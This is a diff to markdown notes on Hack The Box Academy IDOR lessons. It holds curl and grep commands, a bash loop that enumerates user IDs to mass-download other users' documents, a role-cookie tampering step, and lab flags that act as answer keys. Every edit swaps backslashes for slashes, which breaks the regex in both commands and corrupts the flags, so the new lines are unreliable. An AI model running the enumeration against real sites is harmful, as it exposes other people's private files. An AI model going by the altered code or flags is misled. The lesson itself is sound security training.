@@ -1,4 +1,4 @@
----
+﻿---
 icon: user-lock
 ---
 
@@ -163,7 +163,7 @@ This is a common mistake found in web applications suffering from IDOR vulnerabi
 
 We can try manually accessing other employee documents with `uid=3`, `uid=4`, and so on. However, manually accessing files is not efficient in a real work environment with hundreds or thousands of employees. So, we can either use a tool like `Burp Intruder` or `ZAP Fuzzer` to retrieve all files or write a small bash script to download all files, which is what we will do.
 
-We can click on \[`CTRL+SHIFT+C`] in Firefox to enable the `element inspector`, and then click on any of the links to view their HTML source code, and we will get the following:
+We can click on /[`CTRL+SHIFT+C`] in Firefox to enable the `element inspector`, and then click on any of the links to view their HTML source code, and we will get the following:
 
 Code: html
 
@@ -184,7 +184,7 @@ jordanmacia@htb[/htb]$ curl -s "http://SERVER_IP:PORT/documents.php?uid=3" | gre
 As we can see, we were able to capture the document links successfully. We may now use specific bash commands to trim the extra parts and only get the document links in the output. However, it is a better practice to use a `Regex` pattern that matches strings between `/document` and `.pdf`, which we can use with `grep` to only get the document links, as follows:
 
 ```shell-session
-jordanmacia@htb[/htb]$ curl -s "http://SERVER_IP:PORT/documents.php?uid=3" | grep -oP "\/documents.*?.pdf"
+jordanmacia@htb[/htb]$ curl -s "http://SERVER_IP:PORT/documents.php?uid=3" | grep -oP "//documents.*?.pdf"
 
 /documents/Invoice_3_06_2020.pdf
 /documents/Report_3_01_2020.pdf
@@ -200,7 +200,7 @@ Code: bash
 url="http://SERVER_IP:PORT"
 
 for i in {1..10}; do
-        for link in $(curl -s "$url/documents.php?uid=$i" | grep -oP "\/documents.*?.pdf"); do
+        for link in $(curl -s "$url/documents.php?uid=$i" | grep -oP "//documents.*?.pdf"); do
                 wget -q $url/$link
         done
 done
@@ -269,7 +269,7 @@ cat contract_98f13708210194c475687be6106a3b84.pdf
 ```
 {% endcode %}
 
-* HTB{h45h1n6\_1d5\_w0n7\_570p\_m3}
+* HTB{h45h1n6/_1d5/_w0n7/_570p/_m3}
 
 </details>
 
@@ -421,7 +421,7 @@ done
 ```
 {% endcode %}
 
-* HTB{h45h1n6\_1d5\_w0n7\_570p\_m3}
+* HTB{h45h1n6/_1d5/_w0n7/_570p/_m3}
 
 </details>
 
@@ -604,7 +604,7 @@ Now, we can refresh the page to update our cookie, or manually set it as `Cookie
 
 We did not get an error message this time. If we send a `GET` request for the new user, we see that it has been successfully created:
 
-![HTTP GET request to /profile/api.php with headers including Host, User-Agent, and Cookie role=web\_admin. Response: HTTP/1.1 200 OK with JSON data including 'uid', 'uuid', 'role', 'full name', 'email', and 'about'](https://academy.hackthebox.com/storage/modules/134/web_attacks_idor_get_new_user.jpg)
+![HTTP GET request to /profile/api.php with headers including Host, User-Agent, and Cookie role=web/_admin. Response: HTTP/1.1 200 OK with JSON data including 'uid', 'uuid', 'role', 'full name', 'email', and 'about'](https://academy.hackthebox.com/storage/modules/134/web_attacks_idor_get_new_user.jpg)
 
 By combining the information we gained from the `IDOR Information Disclosure vulnerability` with an `IDOR Insecure Function Calls` attack on an API endpoint, we could modify other users' details and create/delete users while bypassing various access control checks in place. On many occasions, the information we leak through IDOR vulnerabilities can be utilized in other attacks, like IDOR or XSS, leading to more sophisticated attacks or bypassing existing security mechanisms.
 
@@ -644,7 +644,7 @@ PUT /profile/api.php/profile/10
 ```
 {% endcode %}
 
-* HTB{1\_4m\_4n\_1d0r\_m4573r}
+* HTB{1/_4m/_4n/_1d0r/_m4573r}
 
 </details>
 
